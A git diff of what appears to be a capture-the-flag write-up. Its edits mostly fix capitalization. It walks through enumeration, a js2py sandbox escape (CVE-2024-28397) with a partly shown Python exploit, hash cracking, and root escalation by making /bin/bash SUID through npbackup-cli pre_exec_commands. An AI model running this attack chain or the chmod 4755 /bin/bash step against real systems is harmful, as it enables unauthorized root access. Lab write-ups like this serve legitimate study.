@@ -1,20 +1,20 @@
 ![!\[alt text\](image-1.png)](nmap.png)
 
-first the service is running a website so browse the website for further analysis.
+First the service is running a website so browse the website for further analysis.
 
 ![!\[alt text\](image.png)](websiteJS.png)
 
-After logged in,it is a simple website that can excute javascript program.
+After logged in, it is a simple website that can execute JavaScript program.
 
 ![!\[alt text\](image.png)](<under download param.png>)
 
-if we run ffuf we find there is /download endpoint so download it to view what cve that it have that we can use to exploit.
+If we run ffuf we find there is /download endpoint so download it to view what cve that it have that we can use to exploit.
 
 ![!\[alt text\](image.png)](rce.png)
 
-CVE-2024-28397 this is the cve so browse for POC available in github [https://github.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape/blob/main/README.md](https://github.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape/blob/main/README.md)
+CVE-2024-28397 this is the cve so browse for POC available in GitHub [https://GitHub.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape/blob/main/README.md](https://GitHub.com/Marven11/CVE-2024-28397-js2py-Sandbox-Escape/blob/main/README.md)
 
-so edit accordingly into a suitable payload.
+So edit accordingly into a suitable payload.
 
 ```python
 import requests
@@ -76,12 +76,11 @@ if __name__ == "__main__":
     exploit()
 ```
 
-
 ![!\[alt text\](image.png)](<hashcrack marco.png>)
 
-here we found user marco hash to crack under .db file and then ssh it to retrieve the user flag and further privilage escalation.
+Here we found user marco hash to crack under. db file and then ssh it to retrieve the user flag and further privilege escalation.
 
-![alt text](image.png)
+![alt text](root.png)
 
 Vulnerability Found: The npbackup-cli tool had a feature called pre_exec_commands that executes commands with root privileges during backup operations.
 
@@ -114,10 +113,10 @@ ls -la /bin/bash
 Output: -rwsr-xr-x 1 root root 1183448 Apr 18 2022 /bin/bash ✅
 ```
 
-yaml
-pre_exec_commands:
-  - /bin/bash -c 'chmod 4755 /bin/bash'
-  - Privilege Escalation: You then ran /bin/bash -p where:
+Yaml
+Pre_exec_commands:
+ - /bin/bash -c 'chmod 4755 /bin/bash'
+ - Privilege Escalation: You then ran /bin/bash -p where:
 
 The -p flag tells bash to preserve privileges when it has the SUID bit set
 
